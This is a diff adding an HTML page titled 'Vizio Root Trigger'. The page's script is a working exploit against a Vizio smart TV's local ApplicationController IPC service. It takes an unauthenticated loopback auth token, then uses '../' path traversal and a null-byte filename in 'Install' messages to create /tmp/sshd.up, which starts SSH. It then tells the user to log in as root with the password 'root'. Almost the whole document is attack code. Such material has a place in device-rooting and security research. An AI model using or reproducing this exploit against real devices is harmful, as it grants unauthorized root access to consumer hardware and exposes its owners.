@@ -1,0 +1,86 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<title>Vizio Root Trigger</title>
+<style>
+  html,body{margin:0;background:#0b1020;color:#e8eef7;font-family:Arial,Helvetica,sans-serif}
+  main{max-width:1200px;margin:0 auto;padding:48px 60px}
+  h1{font-size:58px;margin:0 0 10px}
+  p{font-size:28px;line-height:1.35}
+  #status{font-size:42px;font-weight:bold;margin:26px 0}
+  .ok{color:#7df59b}.err{color:#ff6b6b}.wait{color:#ffd166}
+  pre{font-size:22px;white-space:pre-wrap;background:#131a2e;padding:24px;border-radius:16px;max-height:560px;overflow:auto}
+</style>
+</head>
+<body>
+<main>
+  <h1>Vizio root trigger</h1>
+  <div id="status" class="wait">Working&hellip;</div>
+  <p>This page writes <b>/tmp/sshd.up</b> through the TV's ApplicationController IPC.
+     The stock SSH service watches that file and starts sshd.</p>
+  <pre id="log"></pre>
+</main>
+<script>
+(async function () {
+  var logEl = document.getElementById('log');
+  var statusEl = document.getElementById('status');
+  function log(s) { logEl.textContent += s + '\n'; }
+  function setStatus(s, cls) { statusEl.textContent = s; statusEl.className = cls; }
+  try {
+    // 1. unauthenticated loopback app token
+    var tr = await fetch('http://127.0.0.1:7346/app/get_auth_token', {cache: 'no-store'});
+    var tj = await tr.json();
+    var token = tj && tj.ITEM && tj.ITEM.VALUE;
+    log('get_auth_token: ' + JSON.stringify(tj).slice(0, 200));
+    if (!token) throw new Error('no app token');
+
+    var headers = {'Content-Type': 'application/json', 'AUTH': token};
+    async function ipc(topic, message) {
+      var r = await fetch('http://127.0.0.1:7346/ipc/send', {
+        method: 'PUT', cache: 'no-store', headers: headers,
+        body: JSON.stringify({PROCESS: 'ApplicationController', TOPIC: topic,
+                              MESSAGE: message, TIMEOUT_FOR_RESPONSE: 3000})
+      });
+      var t = await r.text();
+      log('ipc ' + topic + ' [' + r.status + ']: ' + t.slice(0, 300));
+      return t;
+    }
+
+    // 2. confirm the interface
+    await ipc('APIVersion', '');
+
+    var enc = new TextEncoder();
+    function u32(v) { var a = new Uint8Array(4); new DataView(a.buffer).setUint32(0, v, true); return a; }
+    function concat() {
+      var n = 0, i;
+      for (i = 0; i < arguments.length; i++) n += arguments[i].length;
+      var o = new Uint8Array(n), k = 0;
+      for (i = 0; i < arguments.length; i++) { o.set(arguments[i], k); k += arguments[i].length; }
+      return o;
+    }
+    function buildMessage(filename, data) {
+      var fn = enc.encode(filename), dt = enc.encode(data);
+      var bytes = concat(u32(fn.length), fn, u32(0), u32(dt.length), dt);
+      var s = '';
+      for (var i = 0; i < bytes.length; i++) s += String.fromCharCode(bytes[i]);
+      return s;
+    }
+    var traversal = '../'.repeat(15);
+
+    // 3. harmless marker (proof the page ran)
+    await ipc('Install', buildMessage(traversal + 'tmp/root-app-marker\0.snap', 'root-app-ok'));
+
+    // 4. the trigger: creating /tmp/sshd.up starts the stock sshd
+    await ipc('Install', buildMessage(traversal + 'tmp/sshd.up\0.snap', ''));
+
+    setStatus('Trigger sent. sshd should be starting. Log in: ssh root@<TV-IP> (password: root)', 'ok');
+    log('Done.');
+  } catch (e) {
+    setStatus('Error: ' + e, 'err');
+    log('ERROR: ' + (e && e.stack || e));
+  }
+})();
+</script>
+</body>
+</html>
